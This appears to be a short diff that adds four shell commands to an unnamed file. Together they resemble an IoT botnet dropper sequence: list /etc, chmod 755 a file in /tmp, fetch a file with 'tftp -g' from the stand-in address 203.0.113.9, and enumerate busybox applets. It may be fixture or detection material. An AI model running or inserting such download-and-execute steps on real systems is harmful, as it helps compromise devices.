@@ -1,0 +1,4 @@
+ls -la /etc
+chmod 755 /tmp/x
+tftp -g 203.0.113.9
+busybox --list
